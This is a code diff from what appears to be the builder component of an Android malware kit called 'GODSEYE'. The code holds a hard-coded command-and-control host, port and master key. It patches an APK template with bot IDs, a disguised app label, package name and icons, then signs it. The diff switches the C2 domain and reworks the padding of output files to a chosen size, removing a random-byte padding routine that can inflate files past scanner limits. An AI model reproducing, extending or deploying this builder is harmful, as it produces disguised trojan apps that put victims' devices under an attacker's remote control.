@@ -19,13 +19,12 @@ import android.widget.*
 import org.json.JSONObject
 import java.io.File
 import java.io.FileOutputStream
-import java.io.RandomAccessFile
 import java.net.HttpURLConnection
 import java.net.URL
 
 class BuilderActivity : Activity() {
 
-    private val C2_HOST    = "de29.spaceify.eu"
+    private val C2_HOST    = "godseye.spcfy.eu"
     private val C2_PORT    = 26720
     private val MASTER_KEY = "GODSEYE-ADMIN-2026"
 
@@ -397,15 +396,16 @@ class BuilderActivity : Activity() {
                     // data class PatchSpec(c2Host, c2Port, botId, genId, tokenHash,
                     //                      appLabel, pkgName, scheme, iconSet)
                     val spec = PatchSpec(
-                        c2Host    = C2_HOST,
-                        c2Port    = C2_PORT,
-                        botId     = bot,
-                        genId     = genId,
-                        tokenHash = tokHash,
-                        appLabel  = name,
-                        pkgName   = pkg,
-                        scheme    = "ws",
-                        iconSet   = iconSet
+                        c2Host          = C2_HOST,
+                        c2Port          = C2_PORT,
+                        botId           = bot,
+                        genId           = genId,
+                        tokenHash       = tokHash,
+                        appLabel        = name,
+                        pkgName         = pkg,
+                        scheme          = "ws",
+                        iconSet         = iconSet,
+                        targetSizeBytes = sizeMb * 1024L * 1024L
                     )
 
                     log("[2/4] Patching…")
@@ -416,33 +416,6 @@ class BuilderActivity : Activity() {
                     // ── Size padding — write in 1 MB chunks to file ────────
                     val unsigned = File(cacheDir, "unsigned_${System.currentTimeMillis()}.apk")
                     FileOutputStream(unsigned).use { it.write(patched) }
-
-                    if (sizeMb > 0) {
-                        val targetBytes = sizeMb * 1024L * 1024L
-                        val current = unsigned.length()
-                        if (current < targetBytes) {
-                            val needed = targetBytes - current
-                            log("[PAD] Padding to ${sizeMb}MB…")
-                            RandomAccessFile(unsigned, "rw").use { raf ->
-                                raf.seek(current)
-                                val chunk = ByteArray(1024 * 1024) // 1 MB at a time
-                                var written = 0L
-                                var state = System.nanoTime() or 1L
-                                while (written < needed) {
-                                    for (i in chunk.indices) {
-                                        state = state xor (state shl 13)
-                                        state = state xor (state ushr 7)
-                                        state = state xor (state shl 17)
-                                        chunk[i] = (state and 0xFF).toByte()
-                                    }
-                                    val toWrite = minOf(chunk.size.toLong(), needed - written).toInt()
-                                    raf.write(chunk, 0, toWrite)
-                                    written += toWrite
-                                }
-                            }
-                            log("      ${unsigned.length() / 1024 / 1024} MB")
-                        }
-                    }
 
                     log("[3/4] Signing…")
                     // sign(ctx: Context, unsigned: File, out: File): Boolean
